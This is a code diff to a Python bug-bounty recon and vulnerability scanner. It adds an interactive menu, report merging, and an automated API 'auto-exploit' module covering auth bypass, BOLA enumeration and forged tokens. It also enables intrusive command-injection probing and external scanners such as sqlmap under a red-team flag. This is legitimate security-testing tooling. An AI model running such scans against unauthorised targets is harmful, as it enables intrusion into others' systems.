+            chosen = {int(p) for p in picked if p.isdigit() and 1 <= int(p) <= len(_MENU_MODULES)}
+            for i, (flag, _) in enumerate(_MENU_MODULES, 1):
+                if i in chosen:
+                    tokens.append("--" + flag.replace("_", "-"))
+            if _ask_yn("Also run active/intrusive probes (--active)?", default=False):
+                tokens.append("--active")
+            _collect_common(tokens, everything=False)
+            return tokens
+        # ── Presets 1–4 ──
+        preset = next((p for p in _MENU_PRESETS if p[0] == choice), None)
+        if not preset:
+            RAW.print("[yellow]Unknown choice.[/yellow]" if HAS_RICH else "Unknown choice.")
+            return None
+        host = _ask("Target host", "")
+        if not host:
+            return None
+        tokens = ["-t", host] + list(preset[4])
+        _collect_common(tokens, everything=False)
+        return tokens
+    except (EOFError, KeyboardInterrupt):
+        RAW.print("\n[dim]cancelled[/dim]" if HAS_RICH else "\ncancelled")
+        return None
 
 
 def main():
@@ -5727,7 +6814,13 @@ def main():
         description=f"bounty_recon.py v{VERSION} — Bug Bounty Passive Recon & Misconfiguration Scanner",
         formatter_class=argparse.RawDescriptionHelpFormatter
     )
-    ap.add_argument("-t","--target",          required=True, help="Target domain (e.g. example.com)")
+    ap.add_argument("-t","--target",          required=False, help="Target domain (e.g. example.com)")
+    ap.add_argument("--menu", "-i",           action="store_true",
+                    help="Launch the interactive menu (auto-launches when run with no arguments)")
+    ap.add_argument("--combine",              default="", metavar="DIR",
+                    help="Don't scan — merge every *.json report in DIR into ONE combined "
+                         ".md/.html/.json (per-host findings tagged, de-duplicated). Pair with a "
+                         "scan loop that wrote --confirmed-only JSON per host to get one clean report.")
     ap.add_argument("--url",                  help="Override base URL for scanning")
     ap.add_argument("--cors-origin",          action="append", default=[], dest="cors_origins")
     ap.add_argument("--nuclei",               action="store_true", help="Run nuclei")
@@ -5772,7 +6865,8 @@ def main():
     ap.add_argument("--update-templates",     action="store_true", dest="update_templates",
                     help="Run `nuclei -update-templates` before scanning (grab the newest CVE templates)")
     ap.add_argument("--manual",               action="store_true",
-                    help="Write a per-target MANUAL testing playbook (one-liners, bypass matrix, chaining)")
+                    help="Append the short by-hand appendix (credential-only checks) to the single "
+                         "report. The old separate _MANUAL.md is gone — its techniques now run automatically.")
     ap.add_argument("--tools",                action="store_true",
                     help="Audit installed offensive CLIs + print target-wired one-liners")
     ap.add_argument("--install-missing",      action="store_true", dest="install_missing",
@@ -5788,6 +6882,19 @@ def main():
     ap.add_argument("--redteam",              action="store_true",
                     help="Red-team bundle: --full + --manual + all bypass modules + TLS-downgrade + --verify")
     ap.add_argument("--full",                 action="store_true", help="Enable ALL optional modules")
+    # ── v5.9.2: API endpoint auto-exploit (GET/OPTIONS only; never blind writes) ─
+    ap.add_argument("--api-exploit",          action="store_true", dest="api_exploit",
+                    help="Auto-test discovered /api/ endpoints: missing authz, broken auth "
+                         "(forged token accepted), 401/403 bypass (path+header tricks), BOLA/ID "
+                         "enumeration, mass-assignment leads, advertised write methods, and an "
+                         "n8n REST probe w/ version→CVE. GET/HEAD/OPTIONS only — never fires blind "
+                         "PUT/POST/DELETE. Auto-on under --redteam.")
+    ap.add_argument("--auth-a",               action="append", dest="auth_a", metavar="HEADER",
+                    help="Account-A auth header for 2-account IDOR/BOLA auto-diff, e.g. "
+                         "--auth-a 'Cookie: session=...' (repeatable). Needs --auth-b too.")
+    ap.add_argument("--auth-b",               action="append", dest="auth_b", metavar="HEADER",
+                    help="Account-B auth header (repeatable). With --auth-a, enables GET-only "
+                         "cross-user access-control diffing on discovered API endpoints.")
     # ── v4.0: profiles, concurrency, safety gate, output ──────────────────────
     ap.add_argument("--profile",              choices=["passive","safe","aggressive"], default=None,
                     help="passive=read-only recon; safe=+non-destructive probes; aggressive=+injection/active (implies --active)")
@@ -5829,6 +6936,21 @@ def main():
     ap.add_argument("--min-confidence",       type=float, default=0.8, dest="min_confidence")
     args = ap.parse_args()
 
+    # ── Interactive menu: run with no args, or --menu/-i ──────────────────────
+    if args.menu or (len(sys.argv) == 1 and sys.stdin.isatty()):
+        tokens = interactive_menu()
+        if not tokens:
+            return
+        args = ap.parse_args(tokens)
+
+    # ── Combine mode: merge per-host JSON reports into ONE report, then exit ──
+    if args.combine:
+        combine_reports(Path(args.combine), Path(args.out_dir or "."),
+                        args.out or "combined", html=args.html, sarif=args.sarif)
+        return
+    if not args.target:
+        ap.error("-t/--target is required (unless --combine is used)")
+
     # ── Scan profiles: convenience bundles of module flags + safety gate ──────
     if args.profile == "passive":
         # Read-only recon only: no injection, no active probes.
@@ -5846,11 +6968,13 @@ def main():
     # --redteam: full coverage + manual playbook + every bypass module + deep injection
     if args.redteam:
         args.full = True
-        args.manual = args.tools = args.deep = args.content = True
+        args.manual = args.deep = args.content = True
         args.access_bypass = args.tls_downgrade = True
         args.all_hosts = True
         args.verify = True
+        args.active = True        # intrusive injection ON: time-based + the OOB cmdi battery
         args.oob_confirm = True   # auto-confirm blind SSRF/RCE if interactsh-client is present
+        args.api_exploit = True   # auto-test discovered API endpoints (GET/OPTIONS only)
 
     # --verified-only / --confirmed-only imply running verification
     if args.verified_only or args.confirmed_only:
@@ -5863,7 +6987,7 @@ def main():
         args.race = args.idor = args.lfi_xxe = args.wayback = args.param_mine = True
         args.cve = args.idn = args.cache_poison = args.lib_versions = True
         args.access_bypass = args.tls_downgrade = args.xss = True
-        args.manual = args.tools = args.deep = args.cve_feed = args.content = True
+        args.manual = args.deep = args.cve_feed = args.content = True
 
     # --deep needs the discovery modules to have something to test
     if args.deep:
@@ -5901,12 +7025,16 @@ def main():
                            "access_bypass","xss"] if getattr(args,m,False)]
     print_banner(domain, base_url, prof, mods_on, injection_on, args.active)
 
-    # 0. External tool audit (needed for the manual playbook too)
+    # 0. External tool audit (needed for the manual playbook too). Quiet by default:
+    #    a one-line summary; the full per-tool list only with an explicit --tools.
     tool_rows = check_external_tools(domain, org=(args.github_repo or "").split("/")[0])
-    if args.tools:
-        print_tool_audit(tool_rows)
     if args.install_missing:
         install_missing_tools(tool_rows)
+        tool_rows = check_external_tools(domain, org=(args.github_repo or "").split("/")[0])
+    if args.tools:
+        print_tool_audit(tool_rows)
+    else:
+        print_tool_summary(tool_rows)
 
     # 0b. OOB listener — own an interactsh session so blind SSRF/RCE self-confirms.
     if args.oob_confirm:
@@ -6213,6 +7341,12 @@ def main():
         wb_urls = fetch_wayback_params(domain)
         console.print(f"  Found {len(wb_urls)} historical parameterised URL(s)")
         all_endpoints.update(wb_urls[:200])
+        # Enrich with the real discovery tools (gau/waybackurls/katana) when present
+        tool_urls, ran_disc = enrich_urls_with_tools(domain, base_url)
+        if ran_disc:
+            console.print(f"  discovery tools ({', '.join(ran_disc)}) → {len(tool_urls)} URL(s)"
+                          if HAS_RICH else f"  discovery tools: {len(tool_urls)} URL(s)")
+            all_endpoints.update(tool_urls[:2000])
         if args.param_mine:
             live_param_urls = [lh["url"] for lh in live]
             all_params = mine_parameters(wb_urls + live_param_urls)
@@ -6234,6 +7368,41 @@ def main():
         for u in dtargets[:20]:
             for xf in detect_reflected_xss(u): all_findings.append(xf)
             for sf in detect_ssti(u):          all_findings.append(sf)
+        # Full-capability external scanners: dalfox (WAF-evasion + DOM mining + blind),
+        # sqlmap, ghauri — run the real tools, not a re-implementation.
+        ext_findings, ran = run_external_injection(dtargets, oob=args.oob,
+                                                    active=args.active, min_conf=args.min_confidence)
+        if ran:
+            console.print(f"  external scanners: {', '.join(ran)} "
+                          f"→ {len(ext_findings)} finding(s)"
+                          if HAS_RICH else f"  external scanners ({', '.join(ran)}): {len(ext_findings)}")
+        for xf in ext_findings:
+            all_findings.append(xf)
+
+    # 19c. API endpoint auto-exploit (GET/OPTIONS only; never blind writes)
+    if getattr(args, "api_exploit", False):
+        ui.phase("19c. API Endpoint Auto-Exploit")
+        n0 = len(all_findings)
+        auth_a = _header_list_to_dict(getattr(args, "auth_a", None))
+        auth_b = _header_list_to_dict(getattr(args, "auth_b", None))
+        for f in auto_test_api_endpoints(result, base_url):
+            all_findings.append(f)
+        # expanded safe auto-tests: broken-auth, 401/403 bypass, BOLA enum, mass-assign leads
+        console.print("  deep API probe: broken-auth · 403/401 bypass · BOLA/ID enum · mass-assign leads [GET/HEAD only]")
+        for f in api_deep_probe(result, base_url, auth_a=auth_a or None, allow_enum=True):
+            all_findings.append(f)
+        # n8n-specific REST probe + version→CVE mapping (fires only if the host is n8n)
+        for f in n8n_probe(base_url, result):
+            all_findings.append(f)
+        if auth_a and auth_b:
+            console.print("  2-account IDOR/BOLA auto-diff (GET-only) enabled")
+            for f in auto_idor_diff(result, base_url, auth_a, auth_b):
+                all_findings.append(f)
+        elif auth_a or auth_b:
+            console.print("  [dim]--auth-a and --auth-b are both required for the IDOR auto-diff; skipping it.[/dim]"
+                          if HAS_RICH else "  (need both --auth-a and --auth-b for IDOR diff; skipping)")
+        console.print(f"  API auto-exploit produced {len(all_findings)-n0} finding(s) "
+                      "[GET/HEAD/OPTIONS only — no blind writes]")
 
     # 20. S3
     if args.s3:
@@ -6362,13 +7531,18 @@ def main():
         api_eps = [e for e in (result.endpoints or []) if "/api/" in e or e.rstrip("/").endswith("/api")]
         api_eps = list(dict.fromkeys(api_eps))[:20]
         if api_eps:
-            RAW.print("\n  [bold]Manual attack surface — test these by hand (need valid creds):[/bold]"
-                      if HAS_RICH else "\n  Manual attack surface (need creds):")
+            _tested = getattr(args, "api_exploit", False)
+            RAW.print(("\n  [bold]API attack surface[/bold] "
+                       + ("[green](auto-tested this run — nothing confirmed)[/green]:" if _tested
+                          else "[yellow](run --api-exploit/--redteam to auto-test)[/yellow]:"))
+                      if HAS_RICH else "\n  API attack surface:")
             for e in api_eps:
                 RAW.print(f"    [cyan]{e}[/cyan]" if HAS_RICH else f"    {e}")
-            RAW.print("  [dim]→ IDOR/BOLA: swap IDs between two accounts · auth: hit each unauthenticated · "
-                      "mass-assignment on POST/PUT bodies. See the _MANUAL.md playbook.[/dim]"
-                      if HAS_RICH else "  → IDOR/BOLA, broken auth, mass-assignment. See the _MANUAL.md playbook.")
+            RAW.print("  [dim]→ Auto-tested: missing-authz, broken-auth, 401/403 bypass, BOLA/ID-enum. "
+                      "Still need YOUR two test accounts: cross-account IDOR + mass-assignment "
+                      "(add --auth-a/--auth-b, or see the report's by-hand appendix).[/dim]"
+                      if HAS_RICH else
+                      "  → Auto-tested authz/bypass/BOLA. Cross-account IDOR + mass-assignment need --auth-a/--auth-b.")
 
     # ASCII chart
     print_ascii_chart(all_findings)
@@ -6394,6 +7568,7 @@ def main():
                 ui._clear_status()
                 RAW.rule(f"[bold magenta]AI TRIAGE ({provider}/{model})") if HAS_RICH else RAW.print(f"\n=== AI TRIAGE ({provider}/{model})")
                 result.ai_triage = run_ai_triage(all_findings, provider, model, args.ai_min_sev)
+                ui._clear_status()
                 confirmed = [t for t in result.ai_triage if t.get("decision") == "CONFIRMED"]
                 RAW.print(f"  ✅ Confirmed: {len(confirmed)} | ❌ Rejected: "
                           f"{sum(1 for t in result.ai_triage if t.get('decision')=='REJECTED')} | "
@@ -6421,11 +7596,17 @@ def main():
         RAW.print(f"\nSUMMARY: Critical={s['critical']} High={s['high']} Medium={s['medium']} Low={s['low']} Passed={s['passed']}")
 
     generate_markdown(result, md_path)
-    RAW.print(f"\n📄 Markdown: {md_path}")
+    # ONE report: the automated modules now exercise the old MANUAL playbook
+    # (IDOR/BOLA, broken-auth, 403/401 bypass, SSRF, SSTI, SQLi, the OOB cmdi
+    # battery…). We no longer emit a separate _MANUAL.md; only the handful of
+    # checks that genuinely need YOUR test accounts are appended here.
     if args.manual:
-        mp = out_dir / f"{stem}_MANUAL.md"
-        generate_manual_playbook(result, domain, base_url, scan_urls, tool_rows, mp)
-        RAW.print(f"📄 Manual  : {mp}")
+        try:
+            with open(md_path, "a", encoding="utf-8") as fh:
+                fh.write("\n\n" + _residual_manual_md(result, domain, base_url))
+        except Exception:
+            pass
+    RAW.print(f"\n📄 Markdown: {md_path}")
     if args.json:
         generate_json(result, jp)
         RAW.print(f"📄 JSON    : {jp}")
